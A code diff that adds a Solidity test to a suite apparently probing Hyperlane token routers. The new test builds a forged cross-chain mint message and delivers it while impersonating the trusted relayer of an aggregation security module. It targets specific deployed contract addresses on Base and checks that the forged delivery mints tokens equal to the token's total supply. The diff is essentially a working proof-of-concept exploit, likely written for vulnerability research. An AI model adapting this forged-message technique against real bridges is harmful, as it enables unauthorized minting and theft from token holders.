@@ -14,7 +14,9 @@ interface Vm {
     function sign(uint256, bytes32) external returns (uint8, bytes32, bytes32);
     function addr(uint256) external returns (address);
     function etch(address, bytes calldata) external;
+    function prank(address) external;
 }
+interface Relayed { function trustedRelayer() external view returns (address); }
 interface T { function balanceOf(address) external view returns (uint256); function totalSupply() external view returns (uint256); }
 interface Mailbox { function process(bytes calldata, bytes calldata) external payable; function recipientIsm(address) external view returns (address); function nonce() external view returns (uint32); }
 interface Agg { function modulesAndThreshold(bytes calldata) external view returns (address[] memory, uint8); }
@@ -88,4 +90,31 @@ contract HyperlaneMinters {
     }
 
     function test_bbde7efb() public { run(0xBBDE7EFB7a1AB3ED9122a14b33dC5C07D982367E, 56); } // CENT, from BNB Chain
+
+    // An aggregation ISM that needs only one of its modules, one of which is a TrustedRelayerIsm: whatever its relayer key
+    // delivers counts. The test delivers as that key (standing in for an attacker who recovered it), with a part only for it.
+    function relayed(address token, address wrapped, uint32 origin, uint256 amount, bool asRelayer) internal returns (bool ok, uint256 got) {
+        bytes32 sender = Router(token).routers(origin); require(sender != 0, "no router");
+        bytes memory message = abi.encodePacked(uint8(3), uint32(uint256(keccak256(abi.encode(token, asRelayer))) % 1e9), origin, sender, uint32(1), bytes32(uint256(uint160(token))), abi.encodePacked(bytes32(uint256(uint160(ME))), amount));
+        address agg = MB.recipientIsm(token); (address[] memory mods, uint8 need) = Agg(agg).modulesAndThreshold(message);
+        emit log_named_uint("modules", mods.length); emit log_named_uint("modules needed", need);
+        address relayer; bytes memory head; uint256 off = mods.length * 8;
+        for (uint256 i; i < mods.length; i++) {
+            uint8 ty = Msig(mods[i]).moduleType(); emit log_named_uint("module type", ty);
+            if (ty == 6 && relayer == address(0)) { relayer = Relayed(mods[i]).trustedRelayer(); head = abi.encodePacked(head, uint32(off), uint32(off)); }
+            else head = abi.encodePacked(head, uint32(0), uint32(0));
+        }
+        require(relayer != address(0), "no trusted relayer"); emit log_named_address("trusted relayer", relayer);
+        uint256 b = T(wrapped).balanceOf(ME); if (asRelayer) vm.prank(relayer);
+        bytes memory e; (ok, e) = address(MB).call(abi.encodeCall(Mailbox.process, (head, message)));
+        if (!ok) emit log_named_bytes("delivery refused", e);
+        got = T(wrapped).balanceOf(ME) - b;
+    }
+    function test_0720747c() public { // xSPACE (HypXERC20 router minting the xERC20 0x1d149816), from Base
+        address router = 0x0720747CFc571579f4d182C394Dea62FC16914B6; address x = 0x1D1498166DDCEeE616a6d99868e1E0677300056f;
+        uint256 s = T(x).totalSupply(); emit log_named_uint("supply, whole tokens", s / 1e18);
+        (bool ok1, uint256 g1) = relayed(router, x, 8453, s, false); require(!ok1 && g1 == 0, "a stranger passed"); emit log("delivered by anyone else: refused");
+        (bool ok2, uint256 g) = relayed(router, x, 8453, s, true); require(ok2 && g > 0, "relayed delivery failed");
+        emit log_named_uint("forger got, whole tokens", g / 1e18); emit log_named_uint("RAW GOT", g); emit log_named_uint("supply grew, raw", T(x).totalSupply() - s);
+    }
 }
